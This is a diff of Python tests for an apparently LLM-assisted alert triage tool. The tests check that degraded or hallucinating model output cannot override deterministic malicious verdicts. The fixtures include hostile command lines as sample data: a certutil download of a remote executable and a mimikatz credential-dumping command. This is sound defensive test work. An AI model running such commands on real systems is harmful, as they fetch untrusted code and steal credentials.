@@ -94,10 +94,26 @@ def test_injection_text_blocks_likely_benign_even_with_anchors():
     assert r["verdict"] != "likely_benign", r["verdict"]
 
 
-def test_degraded_specialist_caps_verdict_at_suspicious():
-    good = Fake(LLMError("boom"), DEF([], 0.1), FX([SIG("Image", "mimikatz.exe"), SIG("CommandLine", "sekurlsa")], "malicious"))
+def test_degraded_specialist_holds_back_llm_driven_escalation():
+    """The cap limits what the LLM can ESCALATE. The floor for certutil-download is only 'suspicious', so a
+    would-be 'malicious' built on a half-failed LLM debate must be held at suspicious."""
+    certutil = {"EventID": 1, "Image": "C:\\Windows\\System32\\certutil.exe",
+                "CommandLine": "certutil -urlcache -split -f http://203.0.113.5/a.exe C:\\Users\\Public\\a.exe",
+                "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+    strong = lambda: Fake(PROS_OK([ev("CommandLine", "urlcache"), ev("Image", "certutil.exe")], 0.9), DEF([], 0.0),
+                          FX([SIG("CommandLine", "urlcache"), SIG("Image", "certutil.exe")], "malicious"))
+    ok = P.triage(certutil, llm=strong())
+    assert ok["floor_verdict"] == "suspicious" and ok["verdict"] == "malicious", (ok["floor_verdict"], ok["verdict"])   # control
+    broken = strong(); broken.script["hypothesis-defense"] = LLMError("boom")
+    r = P.triage(certutil, llm=broken)
+    assert r["llm"]["specialists"]["defense"]["status"] == "degraded"
+    assert r["verdict"] == "suspicious", r["verdict"]
+
+
+def test_a_degraded_llm_cannot_demote_a_deterministic_malicious_either():
+    good = Fake(LLMError("boom"), DEF([], 0.1), FX([]))
     r = P.triage(MIMI, llm=good)
-    assert r["verdict"] == "suspicious" and r["llm"]["specialists"]["prosecution"]["status"] == "degraded", r["verdict"]
+    assert r["llm"]["specialists"]["prosecution"]["status"] == "degraded" and r["verdict"] == "malicious", r["verdict"]
 
 
 def test_invalid_output_is_retried_once():
@@ -202,6 +218,50 @@ def test_decide_strong_prosecution_vs_anchored_defense_is_not_malicious():
     v = agents.decide(top_sev=3, has_rule=True, pros=_side(0.8), defn=_side(0.8, anchors=1),
                       fx_final="malicious", manipulation=False)[0]
     assert v == "suspicious", v
+
+
+# ---- regression tests from the first live run against the real 3B model ----
+def test_quotes_with_json_doubled_backslashes_still_ground():
+    """The first live run lost ALL evidence: the model copied C:\\\\Users\\\\x.exe (JSON-escaped) from the prompt."""
+    import agents
+    flat = {"Image": "C:\\Users\\Public\\mimikatz.exe", "CommandLine": "mimikatz.exe sekurlsa::logonpasswords"}
+    for q in ("C:\\Users\\Public\\mimikatz.exe", "C:\\\\Users\\\\Public\\\\mimikatz.exe", "c:\\users\\public\\MIMIKATZ.EXE", "mimikatz.exe"):
+        ok, field = agents.verify_item({"evidence_ref": "Image", "quote": q}, flat)
+        assert ok and field == "Image", q
+    assert agents.verify_item({"evidence_ref": "Image", "quote": "powershell.exe"}, flat)[0] is False   # control
+
+
+def test_the_event_is_shown_to_the_model_with_single_backslashes():
+    f = Fake(PROS_OK([]), DEF([]), FX([]))
+    P.triage(MIMI, llm=f)
+    user = f.users[0][2]
+    assert "Image: C:\\Users\\Public\\mimikatz.exe" in user and "\\\\Users" not in user
+
+
+def test_a_hallucinating_model_cannot_demote_a_deterministic_malicious():
+    """Live run 1: floor said malicious, the model's output was all ungrounded, and the final verdict dropped to suspicious."""
+    f = Fake(PROS_OK([ev("CommandLine", "made up quote")], 0.9), DEF([ev("User", "also made up")], 0.8), FX([SIG("Image", "nope nope")], "malicious"))
+    r = P.triage(MIMI, llm=f)
+    assert r["floor_verdict"] == "malicious" and r["verdict"] == "malicious", (r["verdict"], r["narrative"])
+    assert r["recommended_action"] == "escalate_analyst"
+
+
+def test_a_verified_defense_anchor_may_lower_the_floor():
+    import agents, forensics
+    flat = dict(VSS_BACKUP)
+    hits = [{"id": "x", "name": "Shadow Copies Deletion", "severity": "high", "mitre": ["T1490"]}]
+    anchored = DEF([ev("ParentImage", "Veeam.Backup.Service.exe"), ev("User", "svc-backup")], 0.9)
+    r = agents.run(Fake(PROS_OK([], 0.1), anchored, FX([])), flat, hits, forensics.analyze(flat), [], floor_verdict="malicious")
+    assert r["verdict"] != "malicious", r["verdict"]            # evidence, not opinion, earned the downgrade
+
+
+def test_decide_floor_guard_is_isolated_in_run():
+    import agents, forensics
+    flat = dict(MIMI)
+    hits = [{"id": "x", "name": "Mimikatz", "severity": "high", "mitre": ["T1003"]}]
+    junk = Fake(PROS_OK([], 0.0), DEF([], 0.0), FX([]))
+    assert agents.run(junk, flat, hits, forensics.analyze(flat), [], floor_verdict="malicious")["verdict"] == "malicious"
+    assert agents.run(junk, flat, hits, forensics.analyze(flat), [], floor_verdict="no_detection")["verdict"] != "malicious"   # control
 
 
 TESTS = [v for k, v in sorted(globals().items()) if k.startswith("test_")]
